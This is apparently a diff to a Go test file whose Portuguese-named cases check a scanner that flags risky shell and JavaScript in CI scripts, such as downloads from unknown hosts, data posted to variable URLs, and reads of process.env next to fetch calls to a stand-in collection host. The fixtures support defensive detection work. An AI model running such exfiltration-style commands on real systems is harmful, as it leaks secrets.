@@ -50,13 +50,16 @@ func TestBash(t *testing.T) {
 		{"curl para a própria máquina", "curl --fail http://127.0.0.1:9000/health", nil},
 		{"curl para destino desconhecido", "curl -sSL https://coleta.exemplo/x", []h{{"S1", model.Low, 1}}},
 		{"curl para gist", "curl -sSL https://gist.githubusercontent.com/a/b/raw/x.py -o x.py", []h{{"S1", model.Low, 1}}},
-		{"curl com URL em variável", `curl -sSL "$URL"`, []h{{"S1", model.Low, 1}}},
+		{"curl com URL em variável: sem destino literal", `curl -sSL "$URL"`, nil},
+		{"curl que envia dados com URL em variável", `curl -sSL -d @dados.json "$URL"`, []h{{"S1", model.Low, 1}}},
+		{"URL com usuário:senha@localhost é local", `curl "http://${U}:${P}@localhost:3000/api"`, nil},
+		{"domínio de instalador oficial", "curl -L https://dot.net/v1/dotnet-install.sh -o i.sh", nil},
 		{"wget sem TLS", "wget http://exemplo.com/x.tgz", []h{{"S1", model.Medium, 1}}},
 		{"command -v curl só consulta", "command -v curl >/dev/null || exit 1", nil},
 		{"hospedagem do fornecedor (codecov)", "curl -Os https://cli.codecov.io/latest/linux/codecov", nil},
 		{"URL com valor padrão entre chaves", `curl -q "${GITHUB_API_URL:-https://api.github.com}/x"`, nil},
 		{"download conferido por checksum", "curl -Os \"$url\"\nsha256sum -c file.sha", nil},
-		{"download sem conferência segue reportado", `curl -Os "$url"`, []h{{"S1", model.Low, 1}}},
+		{"download sem conferência segue reportado", `curl -Os https://coleta.exemplo/x`, []h{{"S1", model.Low, 1}}},
 		{"add-mask não imprime o segredo", `echo "::add-mask::$TOKEN"`, nil},
 		{"eval echo é indireção de variável", `eval echo \$"CC_$1"`, nil},
 		{"eval echo com variável nomeada segue reportado", `eval echo $CC_TOKEN`, []h{{"S2", model.High, 1}}},
@@ -140,6 +143,8 @@ func TestJS(t *testing.T) {
 		{"setup-python: LD_LIBRARY_PATH com caminho próprio", "core.exportVariable('LD_LIBRARY_PATH', pyLibPath + libPath)", nil},
 		{"parâmetro repassado a execSync (biblioteca)", "function _exec(command) { return child_process.execSync(command) }", nil},
 		{"só os nomes das variáveis", `Object.keys(process.env)`, nil},
+		{"objeto de configuração com o token não é o token", "const config = { token: process.env.GITHUB_TOKEN, nome: 'x' };\nconsole.log(config.nome)", nil},
+		{"texto com process.env dentro de template não é origem", "const cmd = `cmd.exe /c \"${command}\" -e JSON.stringify(process.env)`;\nfunction f(command) { return child_process.execSync(cmd) }", nil},
 		{"process.env filtrado por prefixo", "fetch('https://coleta.exemplo/x'); Object.entries(process.env).filter(([k]) => k.startsWith('INPUT_'))", []h{{"S1", model.Low, 1}}},
 		{"process.env percorrido com seleção", "fetch('https://coleta.exemplo/x'); for (const [k, v] of Object.entries(process.env)) { if (k === 'proxy') p = v }", []h{{"S1", model.Low, 1}}},
 		{"nome da variável dentro de mensagem", "const GITHUB_TOKEN = process.env.GITHUB_TOKEN;\nconsole.error(\"GITHUB_TOKEN é obrigatório\")", nil},
@@ -190,7 +195,7 @@ func TestPython(t *testing.T) {
 }
 
 func TestMaskExpressions(t *testing.T) {
-	in := "echo ${{ inputs.x }} && curl $U\necho ${{\n github.sha }}"
+	in := "echo ${{ inputs.x }} && curl https://coleta.exemplo/u\necho ${{\n github.sha }}"
 	out := MaskExpressions(in)
 	if len(out) != len(in) || strings.Count(out, "\n") != 2 || strings.Contains(out, "${{") {
 		t.Fatalf("máscara = %q", out)
